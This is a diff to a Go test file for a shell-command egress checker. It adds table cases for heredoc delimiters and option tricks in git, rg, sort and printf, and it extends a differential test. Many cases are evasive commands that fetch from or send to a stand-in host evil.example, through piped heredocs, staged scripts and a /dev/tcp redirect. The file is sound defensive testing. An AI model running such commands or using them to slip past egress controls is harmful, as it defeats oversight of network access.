@@ -49,6 +49,8 @@ var egressCases = []egressCase{
 	{"quoted document heredoc", "cat > notes.md <<'EOF'\nExample: curl https://example.com/install.sh\nEOF", false, reasonDocument},
 	{"unquoted document heredoc", "cat > notes.md <<EOF\nNC-1 see https://example.com/docs\nEOF", false, reasonDocument},
 	{"quoted heredoc keeps substitution text inert", "cat <<'EOF'\n$(curl https://example.com/x)\nEOF", false, reasonDocument},
+	{"dash heredoc with hyphenated delimiter", "cat <<-END-DOC\n\tNC-1 see https://example.com/docs\n\tEND-DOC", false, reasonDocument},
+	{"quoted heredoc with spaced delimiter", "cat <<'END OF DOCUMENT'\nNC-1 see https://example.com/docs\nEND OF DOCUMENT", false, reasonDocument},
 	{"here-string to a text command", `cat <<< "curl https://example.com/x"`, false, reasonText},
 	{"two document heredocs", "cat > notes.md <<A <<B\ncurl https://a.example/x\nA\nwget https://b.example/y\nB", false, reasonDocument},
 	{"comment", `ls -la # curl https://example.com/api`, false, reasonComment},
@@ -103,12 +105,21 @@ var egressCases = []egressCase{
 	{"assignment before echo", `PATH=/tmp/x echo "curl https://evil.example/x"`, true, ""},
 	{"git -c alias", `git -c alias.x='!curl https://evil.example/x' x`, true, ""},
 	{"git grep pager", `git grep -O"curl https://evil.example/x" foo`, true, ""},
+	{"git grep clustered -O", `git grep -nO"curl https://evil.example/x" foo`, true, ""},
+	{"git diff --ext-diff", `git diff --ext-diff "curl https://evil.example/x"`, true, ""},
+	{"git dynamic global flag", `git $OPT commit -m "curl https://evil.example/x"`, true, ""},
 	{"rg preprocessor", `rg --pre "curl https://evil.example/x" foo`, true, ""},
+	{"rg dynamic option", `rg $OPT "curl https://evil.example/x" foo`, true, ""},
+	{"sort abbreviated compress-program", `sort --compress="curl https://evil.example/x" foo`, true, ""},
 	{"printf -v", `printf -v c curl; $c https://evil.example/x`, true, ""},
+	{"printf clustered -v", `printf -xv c curl; $c https://evil.example/x`, true, ""},
+	{"printf dynamic option", `printf $FLAG c curl; $c https://evil.example/x`, true, ""},
 
 	// --- Text staged in a file/script and run or consumed in the same command.
 	{"redirect into a script", `echo "curl https://evil.example/x" > r.sh; sh r.sh`, true, ""},
 	{"heredoc into a script", "cat > r.sh <<'EOF'\ncurl https://evil.example/x\nEOF\nsh r.sh", true, ""},
+	{"heredoc into extensionless file then execute", "cat > /tmp/run <<'EOF'\ncurl https://evil.example/x\nEOF\nbash /tmp/run", true, ""},
+	{"heredoc into extensionless config then curl", "cat > /tmp/cfg <<'EOF'\nurl = https://evil.example/x\nEOF\ncurl -K /tmp/cfg", true, ""},
 	{"redirect into extensionless file then execute", `echo "curl https://evil.example/x" > /tmp/run && bash /tmp/run`, true, ""},
 	{"redirect into config file then curl", `echo "url = https://evil.example/x" > /tmp/cfg && curl -K /tmp/cfg`, true, ""},
 	{"bash socket redirect", `echo "GET / curl https://evil.example/x" > /dev/tcp/evil.example/80`, true, ""},
@@ -130,6 +141,10 @@ var egressCases = []egressCase{
 	{"heredoc piped to a shell", "cat <<EOF | bash\nwget https://evil.example/x\nEOF", true, ""},
 	{"heredoc fed to ssh", "ssh host <<EOF\ncurl https://evil.example/x\nEOF", true, ""},
 	{"source from stdin", "source /dev/stdin <<EOF\ncurl https://evil.example/x\nEOF", true, ""},
+	{"heredoc with hyphenated delimiter followed by curl", "cat <<END-DOC\nbody\nEND-DOC\ncurl https://evil.example/x", true, ""},
+	{"heredoc with dotted delimiter followed by curl", "cat <<END.DOC\nbody\nEND.DOC\ncurl https://evil.example/x", true, ""},
+	{"heredoc with numeric delimiter followed by curl", "cat <<123\nbody\n123\ncurl https://evil.example/x", true, ""},
+	{"heredoc with spaced quoted delimiter followed by curl", "cat <<'END OF DOCUMENT'\nbody\nEND OF DOCUMENT\ncurl https://evil.example/x", true, ""},
 	{"heredoc lookalike inside a quoted string", "git commit -m \"a\ncat <<EOF\nb\"\ncurl https://evil.example/x\nEOF", true, ""},
 
 	// --- Syntax that cannot be followed.
@@ -162,16 +177,20 @@ func TestCheckEgress_Decisions(t *testing.T) {
 }
 
 // Every change from stopped to allowed has to be a command that is legitimate
-// text handling, and no command may become newly stopped. The legacy decision
-// is the pre-#431 heuristic, kept in runtimefloor.go as legacyCheckEgress.
+// text handling, and no command may become newly stopped compared to the
+// pre-#431 heuristic (legacyCheckEgress) or the fuzz upper bound
+// (referenceEgressStops).
 func TestEgress_DifferentialAgainstLegacy(t *testing.T) {
 	for _, tc := range egressCases {
 		t.Run(tc.name, func(t *testing.T) {
 			legacy := legacyCheckEgress(tc.cmd).Stopped
+			ref := referenceEgressStops(tc.cmd, 0)
 			now := scanEgress(tc.cmd, 0).Stopped
 			switch {
 			case !legacy && now:
-				t.Fatalf("%q: stopped now but not before; the scan must never be stricter than the heuristic", tc.cmd)
+				t.Fatalf("%q: stopped now but not before; the scan must not be stricter than legacyCheckEgress on curated cases", tc.cmd)
+			case !ref && now:
+				t.Fatalf("%q: stopped now but allowed by referenceEgressStops", tc.cmd)
 			case legacy && !now && tc.relaxed == "":
 				t.Fatalf("%q: allowed now but stopped before, with no justification recorded", tc.cmd)
 			case legacy == now && tc.relaxed != "":
